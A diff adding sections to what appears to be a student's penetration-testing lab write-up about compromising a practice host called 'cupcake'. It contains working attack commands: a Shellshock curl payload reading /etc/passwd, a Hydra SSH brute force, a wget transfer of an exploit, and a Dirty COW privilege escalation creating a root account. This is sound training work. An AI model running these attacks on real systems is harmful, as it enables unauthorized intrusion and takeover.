@@ -184,13 +184,31 @@ This command uses reverse DNS lookups to list hosts and it shows the resolved na
 * sudo nmap -sL --dns-servers 10.0.5.1 10.0.5.0/24 | awk -F 'for ' '/Nmap scan report/{print $2}'
 
 # Exploiting Cupcake
+## How to determine versions
 I determined the versions of the two services exposed by cupcake by using -sV in my script to output the version of the services. I found the OS's and releases on https://unix.stackexchange.com/questions/121001/how-to-upgrade-apache-2-2-15-to-2-4-4-in-centos and https://github.com/dev-sec/ssh-baseline/issues/125. 
-* How you dealt with parsing nmap result with nmaptocsv
-* The techniques you used to invoke remote code execution
-* The generation of a list of passwords and subsequent ssh bruteforce
-* Transfer of files using python and wget or any other mechanism you chose
-* Compiling and running a privilege escalation exploit (It can be different than the demo!)
 
+## Parsing nmap result using nmaptocsv
+Using nmaptcsv i was able to take the results of my nmap scan and put them into an easily readable table. After running the command nmaptocsv -i 'name_of_file' -d ",", I copied the output and pasted it into a google sheet, then I clicked the clipboard button and selected "split text to columns."
+
+## Techniques used to invoke remote code execution
+To invoke remote code execution I used the Shellshock vulnerability. This is a bug in bash that lets you run commands by exploiting how bash handles environment variables. The commands I used looked like this "curl -H 'User-Agent: () { :; }; echo ; /bin/cat /etc/passwd' bash -s :'' http://10.0.5.28/cgi-bin/status."
+
+### What happens when this is run:
+1. I send an HTTP request with a malicious User-Agent header
+2. The web server converts it to an environment variable: HTTP_USER_AGENT='() { :; }; echo ; /bin/cat /etc/passwd'
+3. The web server runs the CGI script using Bash
+4. Bash sees () { and creates a function
+5. Bug triggers: Bash continues and executes /bin/cat /etc/passwd
+6. The output is sent back to me in the HTTP response
+
+## How to generate a list of passwords and use ssh to bruteforce
+To generte a list of passwords I used the command "zcat /usr/share/wordlists/rockyou.txt.gz | grep -i "searchterm" > passwords.txt" where searchterm is the name of the user I was going after. Then I used Hydra to learn the password to the cupcake system using "hydra -l (username) -P passwords.txt 10.0.5.28 ssh." Then once I knew the password, I used SSH to gain access to the cupcake machine.
+
+## How to transfer files using python and wget
+I used wget to transfer the c file from my Linux to the cupcake machine. The command "searchsploit -m (name of c file)" was run so that I could identify what file would be modified once the c file is ran on the cupcake machine. Then I ran "python3 -m http.server (port number of choice)." This command runs an http server on the directory you are in on your machine, this will allowed me to move the c file from my machine to the cupcake machine. Then I created my own directory on the cupcake machine, and I ran "wget http://(my ip):(port number created)/(c file)." This moved the c file over to the cupcake machine and into my created directory. 
+
+## Compiling and running a privilege escalation exploit 
+I ran "gcc (c file) -o cow -lpthread -lcrypt" which changes the c file into an executable file named cow. Because people had already created cow and ran it, i had to use "nano /tmp/passwd.bak" to change the name of the bak file to passwd2.bak so that cow would run properly. After changing that I run cow with "./cow" and it created a root user and allows you to set a password for the account. Then I used "su - (root username)" and the password I just created to get privileged access on the machine.
 
 # Reflections 
 ### Activity 2.1
